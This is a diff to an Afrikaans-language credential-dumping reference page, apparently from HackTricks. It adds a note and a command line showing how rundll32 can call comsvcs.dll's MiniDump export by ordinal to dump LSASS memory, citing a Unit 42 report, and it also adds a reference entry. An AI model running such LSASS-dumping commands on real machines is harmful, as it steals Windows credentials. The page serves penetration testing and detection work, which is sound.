@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **Jy kan hierdie proses outomatiseer met** [**lssasy**](https://github.com/Hackndo/lsassy).
 
+**Ordinaalgebaseerde aanroeping:** `rundll32.exe` kan dieselfde `comsvcs.dll`-uitvoer as `#+000024` aanroep in plaas daarvan om `MiniDump` te benoem. In die gerapporteerde geval het `tasklist` en `find` die LSASS-PID geïdentifiseer. Dit verander die opdragreël, nie die toegang wat nodig is om LSASS te dump nie. Die uitvoerlêer hoef nie ’n `.dmp`-uitbreiding te hê nie.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Lsass stort met Taakbestuurder uit**
 
 1. Regskliek op die taakbalk en klik op Taakbestuurder
@@ -559,9 +565,6 @@ Dit beteken dat **hardewarebinding uitvoer na ’n ander toestel voorkom, maar n
 - Stel ’n waarskuwing in vir **Chrome-geheuestortings** of verdagte geheuetoegang tussen prosesse.
 - Ondersoek herhaalde versoeke vir ’n **Google Wagwoordbestuurder-herstel-PIN** of onverwagte herregistrasie.
 - Onthou dat WebAuthn se **`signCount`** dikwels nie nuttig is vir gesinkroniseerde wagwoordsleutels nie, omdat dit onveranderd kan bly; klassieke kloonopsporing is dus swak.
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
 - [1] [Unit 42 – ’n Ondersoek na jare se onopgemerkte operasies wat hoëwaardesektore geteiken het](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -582,4 +585,4 @@ Dit beteken dat **hardewarebinding uitvoer na ’n ander toestel voorkom, maar n
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - ondersteunde insette en vinnige begin](https://github.com/nikaiw/VMkatz)
 - [18] [0xdf - HTB: Kontrolepunt](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [19] [Eenheid 42 – QUIC en Covert: Nuwe HTTP/3-aangedrewe RAT’s teiken regerings in Suidoos-Asië](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
